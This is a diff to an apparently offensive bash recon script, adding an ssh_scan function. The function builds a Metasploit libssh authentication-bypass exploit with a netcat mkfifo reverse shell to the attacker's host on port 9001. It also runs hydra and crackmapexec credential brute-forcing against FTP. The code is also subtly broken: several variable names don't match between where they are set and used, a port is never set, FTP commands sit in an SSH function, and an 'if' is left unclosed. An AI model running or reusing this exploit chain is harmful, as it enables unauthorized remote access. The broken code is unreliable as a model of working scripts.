@@ -256,3 +256,78 @@ ftp_scan()
     fi
   fi
 }
+
+ssh_scan()
+{
+  # Target IP
+  local target="${1:-}"
+  # XML with services from previous scans result
+  local services_xml="$FOLDER_ROOT/scans/nmap/services_scan.xml"
+  # FTP port, script output, and loot directory
+  local port
+
+  if grep -q 'libssh' "$xml"; then
+    echo -e "${CYAN}[*]${NC} libssh detected."
+
+    # Get target ip for exploit
+    local _target_ip
+    _target_ip="$(dig +short $target | tail -n1)"
+
+    # Get target ip network interface
+    local _iface
+    _iface="$(ip route get $_target_ip 2>/dev/null \
+      | awk '{for(i=1;i<=NF;i++) if ($i=="dev") print $(i+1)}')"
+
+    # Get lhost for metasploit reverse shell
+    local _lhost
+    _lhost="$(ip -4 addr show $iface | awk '/inet /{print $2}' | cut -d/ -f1)"
+
+    # Create rev shell exploit with nmap
+    local _rev_shell_exploit="/tmp/libssh_rev_shell"
+    cat > "$_rev_shell" <<EOF
+use scanner/ssh/libssh_auth_bypass
+set RHOSTS $_target_ip
+set RPORT $_port
+set ACTION EXECUTE
+set CMD 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc $_lhost 9001 >/tmp/f'
+set LHOST $_lhost
+run
+EOF
+    echo -e "${YELLOW}[*]${NC} Run the following command with a netcat listener on port 9001: msfconsole -q -r _rev_shell_exploit"
+
+  if (( BRUTE_FORCE )); then
+    echo -e "${CYAN}[*]${NC} Bruteforce mode was selected."
+    if [[ -z $CREDS ]]; then
+      echo -e "${CYAN}[*]${NC} Initiating bruteforce without credentials."
+      # hydra command
+    elif [[ $CREDS != *:* ]]; then
+      local user=$CREDS
+      echo -e "${YELLOW}[*]${NC} Username known ($user), cracking password..." >&2
+      # Hydra command
+
+    else
+      local user=${CREDS%%:*}
+      local pass=${CREDS#:*}
+
+      if [[ -z $user && -z $pass ]]; then
+        echo -e "${RED}[-]${NC} --creds is empty on both sides of ':'" >&2
+        return 1
+      elif [[ -z $user ]]; then
+        echo -e "${YELLOW}[*]${NC} Password known, cracking username..." >&2
+        hydra -L /usr/share/metasploit-framework/data/wordlists/unix_users.txt -p $pass ftp://$target:$port
+      elif [[ -z $pass ]]; then
+        echo -e "${YELLOW}[*]${NC} Username known ($user), cracking password..." >&2
+        hydra -l $user -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt ftp://$target:$port
+      else
+        echo -e "${GREEN}[*]${NC} Full credentials: $user:$pass" >&2
+        output=$(crackmapexec ftp $target -u $user -p $pass)
+        if [[ $output == *"[+]"* ]]; then
+          echo -e "${GREEN}[*]${NC} Valid FTP credentials found: $user:$pass"
+          return 0
+        else
+          echo -e "${RED}[*]${NC} Invalid credentials: $user:$pass"
+        fi
+      fi
+    fi
+  fi
+}
